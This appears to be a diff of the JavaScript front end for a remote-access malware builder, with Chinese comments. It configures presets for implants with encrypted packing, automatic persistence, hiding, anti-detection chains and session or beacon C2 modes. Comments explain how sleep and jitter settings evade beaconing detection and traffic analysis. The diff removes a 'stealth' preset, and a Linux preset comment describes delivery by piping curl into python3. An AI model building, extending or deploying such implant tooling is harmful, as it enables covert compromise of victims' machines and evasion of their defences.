@@ -61,21 +61,12 @@ async function showTask(tid) {
  * 默认路径零配置。三个场景预设固定住常用组合，高级选项收进 <details>。
  */
 const PRESETS = {
-  // 两个 C# 预设的加壳/隐藏/持久化/对抗配置完全相同，差异只有连接模式
-  // （session 长连接 vs beacon 轮询）与 sleep 间隔。
+  // C# 预设：加壳/隐藏/持久化/对抗配置默认全开，长连接常驻。
   quick:   {lang: "cs",  pack: true,  autopersist: true,  autohide: true,
             evasion: true, evasionStrict: false,
             mode: "session", tr: "tcp", sleep: 5,  jitter: 20,
             hint: "C# 原生 exe + 加密壳。长连接常驻，命令秒级回显，" +
                   "适合自己盯着操作。隐藏/持久化/对抗链同样是上线即自动执行。"},
-  // 免杀优先：beacon + http，无常驻 socket，网络侧只见周期性 HTTPS 轮询；
-  // sleep=90 + jitter=40 使间隔落在 54~126 秒随机，打散周期性 beaconing 特征；
-  // evasionStrict 开严格对抗链，启动略慢、体积略增。代价是每条命令最多等一个周期。
-  stealth: {lang: "cs",  pack: true,  autopersist: true,  autohide: true,
-            evasion: true, evasionStrict: true,
-            mode: "beacon", tr: "http", sleep: 90, jitter: 40,
-            hint: "C# + 加密壳。90 秒轮询（±40% 抖动）走 HTTP，无常驻连接、" +
-                  "外连无固定周期，抗流量分析最强。代价：命令最多等 90 秒才回。"},
   // Linux 轨：单 .py，目标机只需 python3。产物是脚本，一行命令走 curl | python3 -。
   linux:   {lang: "linux", pack: false, autopersist: true, autohide: true,
             evasion: false, evasionStrict: false,
